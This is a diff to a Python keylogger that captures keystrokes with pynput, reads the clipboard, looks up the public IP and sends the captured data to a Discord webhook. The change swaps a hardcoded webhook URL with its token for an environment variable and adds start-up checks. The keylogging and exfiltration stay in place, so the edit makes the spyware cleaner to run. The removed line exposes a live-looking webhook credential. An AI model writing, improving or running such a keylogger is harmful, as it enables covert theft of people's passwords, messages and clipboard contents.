@@ -1,12 +1,12 @@
+import os
 import time
 import threading
 import requests
-import socket
 import pyperclip
 from pynput import keyboard
 
-# Discord webhook URL
-WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1151850027090718761/7i-9-fPmwoYz53yHGbhMW6LbEGhxXggtWP4r_ao0KC6pvOgpsYpxof8ofQNWzQJVWLZ_'
+# Set this in the environment. Do not commit a real webhook.
+WEBHOOK_URL = os.environ.get('DISCORD_WEBHOOK_URL', '').strip()
 
 # Variables to store the logged characters
 logged_characters = []
@@ -24,6 +24,9 @@ def get_public_ip_address():
 
 def send_to_discord_webhook(char_detected):
     global logged_characters
+
+    if not WEBHOOK_URL:
+        return
 
     # Check if there are characters to send
     if logged_characters:
@@ -81,6 +84,9 @@ def start_keylogger():
         pass
 
 if __name__ == "__main__":
+    if not WEBHOOK_URL:
+        raise SystemExit("Set DISCORD_WEBHOOK_URL before running this script.")
+
     try:
         # Create a daemon thread for the keylogger
         keylogger_thread = threading.Thread(target=start_keylogger, daemon=True)
